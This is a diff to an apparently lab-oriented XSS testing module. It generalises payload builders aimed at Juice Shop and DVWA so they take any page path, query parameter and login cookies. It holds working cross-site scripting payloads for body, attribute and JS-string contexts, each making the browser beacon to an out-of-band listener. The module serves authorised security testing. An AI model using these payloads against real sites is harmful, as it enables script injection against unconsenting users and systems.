@@ -17,6 +17,16 @@ drives the body context by default.
 
 Browser-only, so `run` is an integration/lab path; the builders are pure helpers the unit
 tests cover without a browser.
+
+Page/field wiring (2026-12-24, unseen-target follow-up to docs/evidence/red/2026-12-24_unseen-
+target-dvwa.md): which page the payload is injected into and which query parameter carries it
+are now `path`/`param` parameters on `run()` and on each context builder -- the same
+path+field-name pattern `ssrf_oob.py` just gained. Defaults are still Juice Shop's own
+`/#/search` and `q`, unchanged. `run()` also gained `cookies`, for a target whose vulnerable
+page needs a login first (Juice Shop's own search page never did) -- it only seeds the
+browser's cookie jar before the visit, nothing more. The verification standard is untouched:
+`OobCallbackOracle` still requires an actual listener hit, from whatever page/param/cookies a
+caller points this at.
 """
 
 from urllib.parse import quote
@@ -40,33 +50,40 @@ def _beacon_js(listener: str, token: str) -> str:
     return f"new Image().src='{listener.rstrip('/')}/xss/{token}'"
 
 
-def build_search_body(base_url: str, listener: str, token: str) -> tuple[str, str]:
+def build_search_body(
+    base_url: str, listener: str, token: str, *, path: str = SEARCH_PATH, param: str = "q",
+) -> tuple[str, str]:
     """HTML body context (Y-06's original, verified live on Juice Shop's search result).
 
     `<img onerror>` runs a real JS handler when the search sink renders it (proving
     execution, not just HTML injection) and fires reliably headless, unlike an
     `<iframe src="javascript:">`. The Image() beacon avoids any CORS constraint on the
-    callback.
+    callback. `path`/`param`, if given, point this at a different page/query field --
+    the defaults are Juice Shop's own `/#/search?q=`, unchanged.
     """
     payload = f'<img src=x onerror="{_beacon_js(listener, token)}">'
-    return f"{base_url.rstrip('/')}{SEARCH_PATH}?q={quote(payload)}", payload
+    return f"{base_url.rstrip('/')}{path}?{param}={quote(payload)}", payload
 
 
-def build_search_attribute(base_url: str, listener: str, token: str) -> tuple[str, str]:
+def build_search_attribute(
+    base_url: str, listener: str, token: str, *, path: str = SEARCH_PATH, param: str = "q",
+) -> tuple[str, str]:
     """HTML attribute context: the marker lands inside an existing tag's attribute value,
     not between tags. Closes the attribute's own quote first, then adds an `onmouseover`-
     style event attribute that the body builder cannot reach (that one injects a whole new
     tag, this one breaks out of an existing one)."""
     payload = f'" autofocus onfocus="{_beacon_js(listener, token)}" x="'
-    return f"{base_url.rstrip('/')}{SEARCH_PATH}?q={quote(payload)}", payload
+    return f"{base_url.rstrip('/')}{path}?{param}={quote(payload)}", payload
 
 
-def build_search_js_string(base_url: str, listener: str, token: str) -> tuple[str, str]:
+def build_search_js_string(
+    base_url: str, listener: str, token: str, *, path: str = SEARCH_PATH, param: str = "q",
+) -> tuple[str, str]:
     """Inline `<script>` string context: the marker lands inside an existing JS string
     literal, so the payload closes that string and the statement, runs its own statement,
     then re-opens a string so the rest of the original script still parses."""
     payload = f"';{_beacon_js(listener, token)};'"
-    return f"{base_url.rstrip('/')}{SEARCH_PATH}?q={quote(payload)}", payload
+    return f"{base_url.rstrip('/')}{path}?{param}={quote(payload)}", payload
 
 
 build_search = build_search_body  # Y-06's original name, kept for test_xss_callback.py
@@ -93,17 +110,28 @@ def _candidate(url: str, context: str) -> Candidate:
 async def run(
     run_id: str, *, base_url: str = JUICE_SHOP, listener: str = OOB_LISTENER,
     guard: ScopeGuard | None = None, flows: FlowLog | None = None, token: str | None = None,
-    context: str = "html_body",
+    context: str = "html_body", path: str = SEARCH_PATH, param: str = "q",
+    cookies: list[dict] | None = None,
 ) -> VerifiedFinding | None:
-    """Visit the search page with the chosen context's payload, then check the listener."""
+    """Visit the search page with the chosen context's payload, then check the listener.
+
+    `path`/`param`, if given, replace only which page is visited and which query field
+    carries the payload -- the defaults are Juice Shop's own search route, unchanged.
+    `cookies`, if given, seeds the browser's own cookie jar (Playwright's own
+    `add_cookies()` shape) before the visit -- for a target whose vulnerable page needs a
+    login Juice Shop's own search page never did. `OobCallbackOracle` still requires an
+    actual listener hit; nothing here weakens that.
+    """
     builder = CONTEXT_BUILDERS[context]
     token = token or new_token()
-    search_url, payload = builder(base_url, listener, token)
+    search_url, payload = builder(base_url, listener, token, path=path, param=param)
     async with BrowserTool(run_id, guard=guard, flows=flows) as browser:
+        if cookies:
+            await browser._context.add_cookies(cookies)  # noqa: SLF001 - no public API needed beyond this
         await browser.visit(search_url, wait_ms=RENDER_WAIT_MS)
     with HttpTool(run_id, guard=guard, flows=flows) as http:
         verdict, proof = OobCallbackOracle(
             http, token, listener=listener,
-            requests=[{"method": "GET", "path": SEARCH_PATH, "note": f"q={payload}"}],
+            requests=[{"method": "GET", "path": path, "note": f"{param}={payload}"}],
         ).judge()
     return keep(_candidate(search_url, context), verdict, proof)
